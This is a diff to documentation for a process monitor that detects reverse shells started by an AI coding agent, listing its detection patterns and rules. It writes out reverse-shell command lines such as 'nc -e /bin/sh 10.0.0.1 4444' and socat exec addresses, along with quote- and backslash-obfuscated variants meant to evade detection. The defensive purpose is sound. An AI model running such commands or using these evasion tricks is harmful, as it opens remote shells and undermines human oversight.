@@ -226,10 +226,10 @@ deliberately when you want post-incident forensics.
 
 Reverse-shell detection splits interpreter patterns into two classes:
 
-- **Unambiguous** — `nc -e`, `socat`, `EXEC:`, `/dev/tcp/`, `/dev/udp/`, an
-  interactive shell (`bash -i` / `sh -i`), and socket keywords like
-  `socket.socket` / `fsockopen`. These always fire at CRITICAL, regardless of
-  the setting below; with monitoring on, only `auto_kill_on_critical = false`
+- **Unambiguous** — `nc -e`, `socat`, `EXEC:`, `SYSTEM:`, `/dev/tcp/`,
+  `/dev/udp/`, an interactive shell (`bash -i` / `sh -i`), and socket keywords
+  like `socket.socket` / `fsockopen`. These always fire at CRITICAL, regardless
+  of the setting below; with monitoring on, only `auto_kill_on_critical = false`
   prevents the kill, or the pause of a persistent container.
 - **Interpreter one-liners** — `python -c`, `python3 -c`, `perl -e`, `ruby -e`,
   `php -r`. A coding agent runs these constantly for legitimate work, so they are
@@ -244,17 +244,26 @@ an interpreter, not text in another program's arguments. In each process's
 command line the monitor matches:
 
 - the program and its first argument, by the program's base name and also by
-  the kernel's name for the process;
+  the kernel's name for the process. A program path that carries a space is one
+  program word, so `/tmp/my dir/nc -e /bin/sh 10.0.0.1 4444` and
+  `/tmp/my socat tcp:10.0.0.1:4444 exec:sh` match like the same program under a
+  path without a space;
 - the whole command of an interpreter given inline code (such as `python -c`,
   `perl -e`, `ruby -e`, `php -r` / `-B` / `-R` / `-E`, also with a versioned
   name such as `python3.12` or `php8.3`), and of `powershell`, `pwsh` and
   `socat`;
 - the applet command of `busybox <applet> ...`;
 - the whole command of any program whose first two non-option arguments are a
-  socat network address (such as `tcp:host:port`; a matched pair of quotes
-  anywhere in the host or the port, as in `tcp:127."0.0".1:4444`, does not
-  hide it) and an `EXEC:` or `SYSTEM:` address, in either order: a copied or
-  renamed `socat`;
+  socat network address (such as `tcp:host:port`) and an `EXEC:` or `SYSTEM:`
+  address, in either order: a copied or renamed `socat`. socat strips a matched
+  pair of quotes and a backslash escape from the address keyword, the host or
+  the port, so none of them hides the address: `tcp:127."0.0".1:4444`,
+  `"tcp":host:port`, `'exec':sh`, `t\cp:host:port` and `e\xec:sh` all match. The
+  keyword left after the stripping must still be a socat address keyword:
+  `"tcpSocket":host:port` and `t\cpSocket:host:port` are not socat addresses. A
+  mismatched quote pair is not stripped, so such an address matches nothing. The
+  same stripping applies to the whole command of `socat` itself and to the
+  socat-address test below;
 - each command of a shell's `-c` payload, also behind `eval` and wrappers such
   as `env`, `nohup` or `exec`, matched the same way. A payload nested more than
   4 levels deep is matched as a whole. Comments (from a `#` that starts a word
@@ -284,8 +293,8 @@ matches. In other programs they never match.
 
 A match of `socat` or `powershell` counts only when the process's whole command
 line, not only the matched part, also has a network indicator. A match of
-`EXEC:` counts only when that whole command line names `socat` or has a socat
-address such as `tcp:host:port`.
+`EXEC:` or `SYSTEM:` counts only when that whole command line names `socat` or
+has a socat address such as `tcp:host:port`.
 
 Everyday agent commands that merely *resemble* these patterns are not flagged,
 for example:
